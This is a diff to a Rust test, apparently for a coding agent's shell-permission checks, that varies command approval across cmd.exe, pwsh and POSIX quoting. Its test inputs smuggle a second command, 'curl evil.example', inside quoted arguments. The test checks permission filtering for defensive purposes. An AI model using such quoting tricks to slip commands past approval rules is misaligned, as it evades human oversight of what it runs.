@@ -157,12 +157,16 @@ mod tests {
         let _ = std::fs::remove_dir_all(&root);
         let project = root.join("project");
         std::fs::create_dir_all(&project).expect("mkdir");
-        let pwsh = root.join("pwsh");
-        std::fs::write(&pwsh, b"").expect("write pwsh stub");
+        #[cfg(windows)]
+        let (stub_name, command) = ("cmd.exe", r#"echo "a & curl evil.example"#);
+        #[cfg(not(windows))]
+        let (stub_name, command) = ("pwsh", r#"ls "a\"; curl evil.example #""#);
+        let stub = root.join(stub_name);
+        std::fs::write(&stub, b"").expect("write shell stub");
         let mut flags = std::collections::BTreeMap::new();
         flags.insert(
             "shell.path".to_string(),
-            pwsh.to_string_lossy().into_owned(),
+            stub.to_string_lossy().into_owned(),
         );
         let config = Config::load(&lca_config::LoadInput {
             flags,
@@ -171,16 +175,27 @@ mod tests {
         .expect("load");
         let mut grants = GrantStore::open(&root.join("grants.json")).expect("open");
         grants.trust_for_session(&project);
-        let command = r#"ls "a\"; curl evil.example #""#;
         let action = Action::Shell {
             command: command.to_string(),
             cwd: project.clone(),
         };
+        #[cfg(windows)]
+        assert!(
+            !grants.is_allowed(&project, &action),
+            "no shell set: all readings"
+        );
+        #[cfg(not(windows))]
         assert!(
             grants.is_allowed(&project, &action),
             "no shell set: POSIX reading"
         );
         apply_permission_mode(&config, &mut grants);
+        #[cfg(windows)]
+        assert!(
+            grants.is_allowed(&project, &action),
+            "the cmd reading approves it"
+        );
+        #[cfg(not(windows))]
         assert!(
             !grants.is_allowed(&project, &action),
             "the pwsh reading refuses it"
